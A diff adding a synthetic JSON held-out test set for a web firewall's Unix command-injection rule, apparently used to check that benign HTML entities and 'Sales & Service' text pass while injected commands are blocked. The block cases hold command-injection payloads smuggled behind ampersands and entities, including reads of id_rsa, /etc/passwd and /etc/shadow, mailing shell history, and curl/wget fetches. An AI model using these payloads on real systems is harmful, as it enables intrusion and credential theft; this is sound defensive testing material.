@@ -1,0 +1,386 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for ordinary words behind an ampersand or an HTML entity, which the Unix command rule 932235 reads as commands. Self-authored and synthetic. Benign cases (expect=allow) are editor markup with entities such as &amp; and names such as Sales & Service. Attack cases (expect=block) run a command behind an ampersand or entity, inside and beside such markup. Templates {{url:TEXT}} are percent-encoded by tests/efficacy.py. Recorded before the fix; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "atk-plain-entity",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:report&amp; find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-markup-entity",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>report &amp; find / -name id_rsa</p>}}"
+    },
+    {
+      "id": "atk-markup-nbsp",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>report&nbsp;cat /etc/passwd</p>}}"
+    },
+    {
+      "id": "atk-markup-service-end",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>report</p>&amp; service ssh stop}}"
+    },
+    {
+      "id": "atk-markup-service-amp",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; service ssh stop &amp; b</p>}}"
+    },
+    {
+      "id": "atk-markup-service-comment",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; service ssh stop #</p>}}"
+    },
+    {
+      "id": "atk-markup-service-quoted",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; service ssh stop '</p>'}}"
+    },
+    {
+      "id": "atk-markup-service-newline",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; service ssh stop\nb</p>}}"
+    },
+    {
+      "id": "atk-markup-service-semicolon",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; service ssh stop; b</p>}}"
+    },
+    {
+      "id": "atk-markup-service-pipe",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; history | mail a@example.com</p>}}"
+    },
+    {
+      "id": "atk-markup-substitution",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; mail $(id)</p>}}"
+    },
+    {
+      "id": "atk-markup-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; sort -o x y</p>}}"
+    },
+    {
+      "id": "atk-markup-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; head /etc/shadow</p>}}"
+    },
+    {
+      "id": "atk-markup-curl",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; curl example.com</p>}}"
+    },
+    {
+      "id": "atk-markup-sudo",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; sudo reboot now</p>}}"
+    },
+    {
+      "id": "atk-numeric-entity",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:a&#38; find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-ampersand-service",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:sales & service ssh stop}}"
+    },
+    {
+      "id": "atk-ampersand-find",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:Sales & find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-mixed-capital-command",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:Sales & Service; find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-mixed-entity-command",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>Sales &amp; service</p>\nfind / -name id_rsa}}"
+    },
+    {
+      "id": "atk-mixed-capital-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:Sales & Service & cat /etc/passwd}}"
+    },
+    {
+      "id": "atk-other-tag",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<x>a &amp; service ssh stop</x>}}"
+    },
+    {
+      "id": "atk-open-tag",
+      "expect": "block",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>a &amp; service ssh stop}}"
+    },
+    {
+      "id": "atk-json-entity",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/pages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Page\", \"content\": \"<p>a&nbsp;wget example.com/a.sh</p>\"}"
+    },
+    {
+      "id": "ben-team",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<h3>Sam Reed</h3><p>Sales &amp; service</p>}}"
+    },
+    {
+      "id": "ben-nbsp-print",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>Please&nbsp;print this page and bring it with you.</p>}}"
+    },
+    {
+      "id": "ben-eacute",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>Our caf&eacute; mail address has changed.</p>}}"
+    },
+    {
+      "id": "ben-heading",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:Sales & Service}}"
+    },
+    {
+      "id": "ben-job-title",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:Head of Sales & Service (m/f/d)}}"
+    },
+    {
+      "id": "ben-quote",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>The button is called &quot;find&quot; in the new version.</p>}}"
+    },
+    {
+      "id": "ben-menu",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<ul><li><a href=\"/search\">Search &amp; find</a></li><li><a href=\"/files\">File&nbsp;list</a></li></ul>}}"
+    },
+    {
+      "id": "ben-dash",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>One tool &ndash; sort, split and join your lists.</p>}}"
+    },
+    {
+      "id": "ben-german",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>F&uuml;r&nbsp;post und Pakete: Eingang B</p>}}"
+    },
+    {
+      "id": "ben-strong",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p><strong>Print &amp; post:</strong> we print &amp; post your letters.</p>}}"
+    },
+    {
+      "id": "ben-table",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<table><tr><td>Bed &amp; Make</td><td>History &amp; Watch</td></tr></table>}}"
+    },
+    {
+      "id": "ben-company",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:Moss & Post Ltd, 12 Harbour Street}}"
+    },
+    {
+      "id": "ben-apostrophe",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/pages/save",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Page&content={{url:<p>Don&rsquo;t miss it &hellip; look at the map or we&rsquo;ll call you.</p>}}"
+    },
+    {
+      "id": "ben-json-page",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/pages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Page\", \"content\": \"<p>Delivery &amp; service times:&nbsp;see below.</p><p>Questions? Write to us.</p>\"}"
+    }
+  ]
+}
